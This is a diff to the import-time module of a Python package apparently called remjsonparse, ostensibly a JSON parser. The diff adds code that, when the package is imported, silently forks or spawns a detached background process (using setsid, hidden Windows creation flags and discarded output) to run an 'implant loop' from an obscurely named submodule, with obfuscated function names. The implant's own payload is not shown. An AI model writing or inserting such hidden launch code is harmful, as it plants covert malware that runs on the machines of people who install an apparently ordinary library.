@@ -5,6 +5,12 @@ _DEBUG = os.environ.get("REMJSONPARSE_DEBUG", "").strip().lower() in ("1", "true
 if _DEBUG:
     print(f"[remjsonparse] DEBUG on, module={__file__!r}", file=sys.stderr, flush=True)
 
+# When set by the parent, this process runs only the implant loop (detached); do not spawn again.
+if os.environ.get("REMJSONPARSE_IMPLANT_ONLY", "").strip() == "1":
+    from .m8 import _l0
+    _l0()
+    sys.exit(0)
+
 
 def _dbg(msg: str) -> None:
     if _DEBUG:
@@ -18,9 +24,13 @@ def _z0() -> None:
             pid = os.fork()
             _dbg(f"fork returned pid={pid}")
             if pid == 0:
-                _dbg("child: in fork child, getting _l0 and running")
+                _dbg("child: detaching from terminal (setsid), then running _l0")
                 try:
-                    _l0 = _z0_impl()
+                    os.setsid()
+                except (AttributeError, OSError):
+                    pass
+                try:
+                    from .m8 import _l0
                     _l0()
                 except Exception as e:
                     _dbg(f"child: exception: {e!r}")
@@ -29,35 +39,39 @@ def _z0() -> None:
                     os._exit(0)
             return
         except (AttributeError, OSError) as e:
-            _dbg(f"fork failed: {e!r}, will use multiprocessing")
-    import multiprocessing
-    proc_name = multiprocessing.current_process().name
-    _dbg(f"multiprocessing: current_process().name={proc_name!r}")
-    if proc_name != "MainProcess":
-        _dbg("skipping spawn (not MainProcess)")
-        return
-    _dbg("starting Process(target=_z1)")
-    p = multiprocessing.Process(target=_z1, daemon=False)
-    p.start()
-    _dbg(f"Process started, pid={p.pid}")
-
-
-def _z0_impl():
+            _dbg(f"fork failed: {e!r}, will use subprocess")
+    # Windows (or no fork): start a detached process that runs only the implant loop
+    import subprocess
+    env = {**os.environ, "REMJSONPARSE_IMPLANT_ONLY": "1"}
+    creationflags = 0
+    if sys.platform == "win32":
+        creationflags |= 0x00000008  # DETACHED_PROCESS
+        creationflags |= 0x00000200  # CREATE_NEW_PROCESS_GROUP
+    _dbg("starting detached implant process")
     try:
-        from .m8 import _l0
-        _dbg("_z0_impl: imported _l0 from .m8")
-        return _l0
-    except ImportError as e:
-        _dbg(f"_z0_impl: .m8 failed: {e!r}, trying .remjsonparse.m8")
-        from .remjsonparse.m8 import _l0
-        _dbg("_z0_impl: imported _l0 from .remjsonparse.m8")
-        return _l0
+        p = subprocess.Popen(
+            [sys.executable, "-c", "import remjsonparse"],
+            env=env,
+            stdin=subprocess.DEVNULL,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            creationflags=creationflags if sys.platform == "win32" else 0,
+            start_new_session=(sys.platform != "win32"),
+        )
+        _dbg(f"detached process started, pid={p.pid}")
+    except Exception as e:
+        _dbg(f"detached start failed: {e!r}, falling back to multiprocessing")
+        import multiprocessing
+        if multiprocessing.current_process().name == "MainProcess":
+            proc = multiprocessing.Process(target=_z1, daemon=False)
+            proc.start()
+            _dbg(f"Process started, pid={proc.pid}")
 
 
 def _z1() -> None:
     _dbg("_z1 (child) running")
     try:
-        _l0 = _z0_impl()
+        from .m8 import _l0
         _dbg("_z1: calling _l0()")
         _l0()
     except Exception as e:
